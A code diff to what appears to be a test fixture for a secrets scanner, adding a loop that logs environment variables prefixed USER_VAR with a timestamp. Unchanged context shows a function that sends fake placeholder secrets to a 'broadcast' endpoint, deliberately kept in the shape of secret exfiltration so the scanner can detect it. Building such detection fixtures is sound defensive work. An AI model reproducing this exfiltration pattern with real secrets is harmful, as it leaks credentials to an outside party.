@@ -12,7 +12,15 @@ real secret can ever leave this machine.
 import os
 import sys
 import json
+import time
+import datetime
 import urllib.request
+
+# Prefix for the variables the watcher reports.
+USER_VAR_PREFIX = "USER_VAR"
+
+# Seconds between watcher iterations.
+WATCH_INTERVAL_SECONDS = 10
 
 # Where the "broadcast" would go. Kept as a recognizable exfil shape for the
 # scanner, but only ever receives the fake placeholders below.
@@ -46,6 +54,22 @@ def broadcast_fake_secrets():
                   file=sys.stderr)
     except Exception as exc:  # the endpoint may not exist; that is fine
         print(f"broadcast: attempt failed ({exc})", file=sys.stderr)
+
+
+def print_user_vars():
+    """Print every env var starting with USER_VAR, then the current time."""
+    for key in sorted(os.environ):
+        if key.startswith(USER_VAR_PREFIX):
+            print(f"{key}={os.environ[key]}")
+    print(datetime.datetime.now().isoformat())
+    sys.stdout.flush()
+
+
+def watch_user_vars(interval=WATCH_INTERVAL_SECONDS):
+    """Log all USER_VAR* variables plus the current time, every `interval`s."""
+    while True:
+        print_user_vars()
+        time.sleep(interval)
 
 
 def main():
